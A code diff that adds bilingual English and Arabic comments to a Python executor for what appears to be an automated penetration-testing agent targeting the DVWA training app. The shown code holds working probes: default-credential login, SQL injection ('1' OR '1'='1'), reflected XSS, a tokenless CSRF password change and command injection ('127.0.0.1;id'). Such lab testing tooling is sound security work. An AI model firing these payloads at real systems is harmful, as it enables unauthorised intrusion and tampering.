@@ -26,19 +26,23 @@ SQLI_ERRORS = ("you have an error in your sql syntax", "mysqli_sql_exception",
 
 
 def _now():
+    # _now(): current UTC timestamp — بيرجّع الوقت الحالي بالتوقيت العالمي في صيغة موحّدة
     return datetime.now(timezone.utc).isoformat(timespec="seconds")
 
 
 def _hash(text):
+    # _hash(): sha256 of the output — بصمة للمخرج عشان الدليل ما يتغيّرش
     return hashlib.sha256(text.encode("utf-8", "replace")).hexdigest()
 
 
 def _host(url):
+    # _host(): hostname from a url — بيطلّع اسم الهوست من اللينك
     return (urlparse(url).hostname or "").lower()
 
 
 class Executor:
     def __init__(self, timeout=5):
+        # __init__(): one session per run — كوكي جار واحد للرن كله عشان السلسلة تفضل متماسكة
         self.timeout = timeout
         # One cookie jar per run: the session is how a chain holds together.
         self._jar = http.cookiejar.CookieJar()
@@ -48,6 +52,7 @@ class Executor:
 
     # --- the one public method --------------------------------------------
     def run(self, step, step_index, ref):
+        # run(): execute one allowed step — بينفّذ الخطوة ويسجّل نتيجتها كدليل، وحتى الكراش بيبقى دليل
         started = _now()
         try:
             ok, code, out, err = self._dispatch(step)
@@ -68,6 +73,7 @@ class Executor:
         )
 
     def _dispatch(self, step):
+        # _dispatch(): route tool -> method — بيوجّه كل أداة للدالة بتاعتها
         if step.tool == "http_get":
             return self._http_get(step.args)
         if step.tool == "port_check":
@@ -80,6 +86,7 @@ class Executor:
 
     # --- the tools --------------------------------------------------------
     def _http_get(self, args):
+        # _http_get(): GET inside scope — بيجيب الصفحة، والـ redirect برّه النطاق بيتحسب فشل
         url = args["url"]
         req = urllib.request.Request(url, headers={"User-Agent": USER_AGENT})
         try:
@@ -97,6 +104,7 @@ class Executor:
         return True, status, head + body, ""
 
     def _port_check(self, args):
+        # _port_check(): TCP connect test — بيجرّب يفتح البورت ويقرا البانر لو فتح
         host, port = args["host"], int(args["port"])
         with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as sock:
             sock.settimeout(self.timeout)
@@ -117,6 +125,7 @@ class Executor:
         nuclei is a separate program, so we call it with a fixed argument list
         and never build a shell string: nothing from the model reaches a shell.
         """
+        # _nuclei(): run the scanner safely — بينادي nuclei بقائمة arguments ثابتة، من غير شِل
         url = args["url"]
         budget = int(args.get("timeout", 180))
         cmd = ["nuclei", "-u", url, "-jsonl", "-silent", "-no-color",
@@ -137,6 +146,7 @@ class Executor:
         The session cookie from login is reused, which is what lets the next
         step act on a page that only exists after authentication.
         """
+        # _web_probe(): login / sqli / xss / csrf / cmd — بيختار الأكشن المطلوب وينفّذه
         action = str(args.get("action", "")).lower()
         base = str(args.get("url", "")).rstrip("/")
         if action == "login":
@@ -152,6 +162,7 @@ class Executor:
         return False, None, "", "unknown web_probe action %r" % action
 
     def _get(self, url):
+        # _get(): authenticated GET — بيجيب صفحة بنفس الجلسة الحالية
         req = urllib.request.Request(url, headers={"User-Agent": USER_AGENT})
         try:
             resp = self._opener.open(req, timeout=self.timeout)
@@ -162,6 +173,7 @@ class Executor:
             return status, resp.read(400000).decode("utf-8", "replace")
 
     def _probe_login(self, base, args):
+        # _probe_login(): log in + set security low — بيعمل لوجين، يمسك الـ token ويثبّت المستوى
         user = str(args.get("username", "admin"))
         password = str(args.get("password", "password"))
         _, form = self._get(base + "/login.php")
@@ -209,6 +221,7 @@ class Executor:
 
     def _probe_sqli(self, base):
         """Boolean test: the injected OR must return more rows than the plain id."""
+        # _probe_sqli(): boolean SQLi — بيقارن عدد الصفوف قبل وبعد الحقن
         plain = base + "/vulnerabilities/sqli/?id=1&Submit=Submit"
         _, before = self._get(plain)
         payload = "1' OR '1'='1"
@@ -222,6 +235,7 @@ class Executor:
         return confirmed, status, out, "" if confirmed else "row count did not change under injection"
 
     def _probe_xss(self, base):
+        # _probe_xss(): reflected XSS — بيشوف السكربت رجع في الصفحة من غير تهريب
         payload = "<script>alert('%s')</script>" % XSS_MARKER
         url = base + "/vulnerabilities/xss_r/?name=" + urllib.parse.quote(payload)
         status, body = self._get(url)
@@ -238,6 +252,7 @@ class Executor:
         """DVWA changes the password over a plain GET with no token.
         We set it to the same value, so the proof costs nothing.
         """
+        # _probe_csrf(): tokenless password change — بيراجع هل تغيير كلمة السر حصل من غير رمز تحقق
         url = (base + "/vulnerabilities/csrf/?password_new=password"
                        "&password_conf=password&Change=Change")
         status, body = self._get(url)
@@ -248,6 +263,7 @@ class Executor:
 
     def _probe_cmd(self, base):
         """Command injection: send an extra shell command after the ip value."""
+        # _probe_cmd(): command injection — بيحقن أمر بعد الـ ip وبيدوّر على ناتج الأمر
         payload = "127.0.0.1;id"
         data = urllib.parse.urlencode({"ip": payload, "Submit": "Submit"}).encode("utf-8")
         req = urllib.request.Request(
